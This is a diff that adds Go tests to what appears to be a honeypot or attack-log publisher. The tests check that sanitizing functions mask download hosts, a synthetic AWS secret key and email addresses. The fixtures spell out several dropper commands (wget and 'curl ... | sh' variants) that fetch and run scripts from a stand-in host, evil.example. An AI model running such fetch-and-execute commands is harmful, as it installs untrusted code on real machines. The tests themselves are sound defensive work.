@@ -97,3 +97,54 @@ func TestSanitizeHidesDownloadHostsAndKeys(t *testing.T) {
 		t.Errorf("public feed message keeps the download host: %q", ev.Msg)
 	}
 }
+
+func TestMaskingCatchesRealDropperShapes(t *testing.T) {
+	cases := []struct{ cmd, out string }{
+		{`direct command: wget evil.example/x.sh`, ""},
+		{`wget "evil.example/x.sh"`, "Resolving evil.example... failed"},
+		{`nohup wget evil.example/x.sh &`, "Resolving evil.example... failed"},
+		{`sudo curl -fsSL evil.example/i.sh | sh`, ""},
+		{`echo "wget evil.example/x.sh" | sh`, ""},
+		{`sh -c "curl -fsSL evil.example/i.sh | sh"`, ""},
+		{`wget evil.example&`, ""},
+		{`(wget evil.example/x.sh)`, ""},
+		{`wget EVIL.example/x`, "Resolving evil.example... failed"},
+		{`cat run.sh`, "#!/bin/sh\nwget evil.example/arm7\n"},
+	}
+	for _, c := range cases {
+		got := publicCmds([]Cmd{{Cmd: c.cmd, Out: c.out}})[0]
+		for _, s := range []string{got.Cmd, got.Out} {
+			if strings.Contains(strings.ToLower(s), "evil.example") {
+				t.Errorf("host leaked for %q / %q: %q", c.cmd, c.out, s)
+			}
+		}
+		if s := sanitize(c.cmd + " " + c.out); strings.Contains(strings.ToLower(s), "evil.example") {
+			t.Errorf("sanitize leaked the host for %q: %q", c.cmd, s)
+		}
+	}
+	ev := publicEvent(Event{Msg: "direct command: wget evil.example/x.sh"})
+	if strings.Contains(ev.Msg, "evil.example") {
+		t.Errorf("public feed leaked a one-off download host: %q", ev.Msg)
+	}
+}
+
+func TestMaskingHidesWholeAWSSecret(t *testing.T) {
+	sec := "+" + strings.Repeat("aB3/", 9) + "xy/" // 40 chars, starts with + and ends with /
+	if len(sec) != 40 {
+		t.Fatalf("bad fixture length %d", len(sec))
+	}
+	for _, s := range []string{
+		maskShellText("export AWS_SECRET_ACCESS_KEY="+sec+" ok", nil, 300),
+		sanitize("aws_secret_access_key = " + sec),
+	} {
+		if strings.Contains(s, "aB3/aB3") || strings.Contains(s, "xy/") {
+			t.Errorf("part of the secret is visible: %q", s)
+		}
+	}
+}
+
+func TestSanitizeHidesEmails(t *testing.T) {
+	if s := sanitize("echo x | mail ops@corp.example"); strings.Contains(s, "ops@corp.example") {
+		t.Errorf("email reached a public wall: %q", s)
+	}
+}
